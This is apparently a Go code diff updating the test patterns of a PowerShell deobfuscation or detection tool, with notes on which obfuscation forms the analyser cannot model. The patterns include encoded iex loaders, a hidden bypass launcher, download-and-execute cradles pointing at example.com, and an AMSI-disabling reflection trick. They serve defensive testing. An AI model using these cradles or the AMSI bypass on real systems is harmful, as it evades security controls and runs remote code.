@@ -26,7 +26,6 @@ type pattern struct {
 }
 
 const (
-	noBytes = "bytes are not modelled"
 	loops   = "loops are not followed"
 	control = "nothing is known behind or inside if, try, foreach and function"
 	killed  = "nothing is known behind code that is not modelled"
@@ -77,7 +76,7 @@ var patterns = []pattern{
 	{"hex-prefix", `$h='{HEX-}';iex([Text.Encoding]::ASCII.GetString([byte[]]($h.Split('-')|%{[byte]('0x'+$_)})))`, ""},
 	{"hex-replace-split", `$h='{HEX}';iex([Text.Encoding]::ASCII.GetString([byte[]]-split($h -replace '..','0x$& ')))`, ""},
 	{"hex-matches", `$h='{HEX}';iex(-join([regex]::Matches($h,'..')|%{[char][convert]::ToByte($_.Value,16)}))`, ""},
-	{"hex-lookbehind", `$h='{HEX}';iex(-join($h -split '(?<=\G..)' | ?{$_} | %{[char][convert]::ToInt32($_,16)}))`, noBytes},
+	{"hex-lookbehind", `$h='{HEX}';iex(-join($h -split '(?<=\G..)' | ?{$_} | %{[char][convert]::ToInt32($_,16)}))`, "Go has no lookbehind in regular expressions"},
 	{"hex-for-loop", `$h='{HEX}';$s='';for($i=0;$i -lt $h.Length;$i+=2){$s+=[char][convert]::ToInt32($h.Substring($i,2),16)};iex $s`, loops},
 	{"octal", `iex(-join('{OCT}' -split ',' | %{[char][convert]::ToInt32($_,8)}))`, ""},
 	{"binary", `iex(-join('{BIN}'.Split(',') | %{[char][convert]::ToInt32($_,2)}))`, ""},
@@ -89,7 +88,7 @@ var patterns = []pattern{
 	{"xor-b64-bytes", `$b=[Convert]::FromBase64String('{XOR}');$p=[byte[]]($b|%{$_ -bxor 0x23});iex([Text.Encoding]::UTF8.GetString($p))`, ""},
 	{"xor-b64-key-var", `$k=35;$d='{XOR}';iex([Text.Encoding]::ASCII.GetString(([Convert]::FromBase64String($d)|%{$_ -bxor $k})))`, ""},
 	{"xor-for-loop", `$b=[Convert]::FromBase64String('{XOR}');for($i=0;$i -lt $b.Count;$i++){$b[$i]=$b[$i] -bxor 35};iex([Text.Encoding]::ASCII.GetString($b))`, loops},
-	{"xor-rolling-key", `$k='#';$i=0;$b=[Convert]::FromBase64String('{XOR}');iex(-join($b|%{[char]($_ -bxor [byte][char]$k[$i++ % $k.Length])}))`, noBytes},
+	{"xor-rolling-key", `$k='#';$i=0;$b=[Convert]::FromBase64String('{XOR}');iex(-join($b|%{[char]($_ -bxor [byte][char]$k[$i++ % $k.Length])}))`, "a counter that a pipeline changes is not followed"},
 
 	// launchers around -enc
 	{"enc", `powershell -NoP -NonI -W Hidden -Exec Bypass -Enc {B16}`, ""},
@@ -103,8 +102,9 @@ var patterns = []pattern{
 	// Invoke-Expression by other names
 	{"iex-comspec", `& ($env:ComSpec[4,15,25]-join'') ('IEX (New-Object Net.WebClient).Downlo'+'adString(''http://exam'+'ple.com/iex-comspec'')')`, ""},
 	{"iex-pshome", `.($PSHome[4]+$PSHome[30]+'x') ('IEX (New-Object Net.WebClient).Downlo'+'adString(''http://exam'+'ple.com/iex-pshome'')')`, ""},
-	{"iex-gcm", `$b='{B8}';&(gcm i*x)([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))`, noBytes},
-	{"iex-gal", `$b='{B8}';&(gal iex)([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))`, noBytes},
+	{"iex-gcm", `$b='{B8}';&(gcm i*x)([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))`, "what a wildcard finds depends on the machine; the URL shows"},
+	{"iex-gcm-name", `$b='{B8}';.(Get-Command Invoke-Expression)([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))`, ""},
+	{"iex-gal", `$b='{B8}';&(gal iex)([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))`, ""},
 	{"iex-format", `$b='{B8}';&('{1}{0}' -f 'ex','i')([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b)))`, ""},
 	{"format-url", `iex ('{2}{0}{1}' -f 'lient).DownloadString(''http://exam','ple.com/format-url'')','IEX (New-Object Net.WebC')`, ""},
 	{"amsi-split", `$a='System.Management.Automation.A'+'msiUtils';[Ref].Assembly.GetType($a).GetField('am'+'siInitFailed','NonPublic,Static').SetValue($null,$true);iex ('IEX (New-Object Net.WebClient).Downlo'+'adString(''http://exam'+'ple.com/amsi-split'')')`, ""},
